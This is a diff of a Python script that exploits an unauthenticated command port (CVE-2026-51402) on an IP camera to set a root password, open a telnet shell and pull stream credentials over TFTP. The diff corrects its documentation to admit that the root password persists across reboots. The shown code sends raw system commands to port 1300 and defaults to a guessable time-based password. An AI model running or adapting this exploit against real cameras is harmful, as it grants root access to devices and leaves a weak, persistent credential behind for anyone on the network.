@@ -7,20 +7,21 @@ It prints:
   - RTSP/ONVIF users : the stream credentials (RTSP :8554, ONVIF :6688)
 
 How it works: the firmware exposes an unauthenticated command channel on TCP 1300
-(CVE-2026-51402). This script uses it to set a TEMPORARY root password (cleared on
-the next reboot, nothing written to flash), logs in over telnet, reads the token
-from the config file, and pulls the (obfuscated) credential DB over TFTP to decode
-the RTSP/ONVIF users locally.
+(CVE-2026-51402). This script uses it to set a root password, logs in over telnet,
+reads the token from the config file, and pulls the (obfuscated) credential DB over
+TFTP to decode the RTSP/ONVIF users locally. The camera saves the new password in
+/app/userdata/shadow, so it persists across reboots (anyone on the network can set
+it the same way; keep the camera on a trusted network).
 
-Usage:   python3 extract_credentials.py <camera-ip> [temp-password]
+Usage:   python3 extract_credentials.py <camera-ip> [root-password]
 Only run it against a camera you own.
 """
 import base64, socket, struct, sys, threading, time, re, json
 
 if len(sys.argv) < 2:
-    sys.exit("usage: python3 extract_credentials.py <camera-ip> [temp-password]")
+    sys.exit("usage: python3 extract_credentials.py <camera-ip> [root-password]")
 CAM = sys.argv[1]
-PW = sys.argv[2] if len(sys.argv) > 2 else "hatmp" + str(int(time.time()) % 100000)
+PW = sys.argv[2] if len(sys.argv) > 2 else "ha" + str(int(time.time()) % 100000)
 TFTP_PORT = 6969
 GROUPCFG = "/app/userdata/ZJCONF/config/groupcfg.db"
 IPCDB = "/app/userdata/ipc.db"
@@ -35,7 +36,7 @@ def my_ip_for(host):
 MYIP = my_ip_for(CAM)
 
 
-# ---- port 1300 (set temp root password) -------------------------------------
+# ---- port 1300 (set root password) ------------------------------------------
 def send_system(cmd):
     s = socket.create_connection((CAM, 1300), 3)
     s.sendall(f"<SYSTEM>{cmd}</SYSTEM>".encode()); s.settimeout(2)
@@ -167,7 +168,7 @@ def decode_ipcdb(raw):
 
 
 def main():
-    # 1) get a shell (set the temp password via port 1300, retry; it is flaky)
+    # 1) get a shell (set the root password via port 1300, retry; it is flaky)
     s = None
     try:
         s = telnet_session()
@@ -225,7 +226,7 @@ def main():
             print(f"  {u} / {p}")
     else:
         print("RTSP/ONVIF: could not read; model default is admin / admin123456")
-    print("\n(the temporary root password clears on the next reboot)")
+    print(f"\n(root password '{PW}' is saved in /app/userdata/shadow and survives reboots)")
 
 
 if __name__ == "__main__":
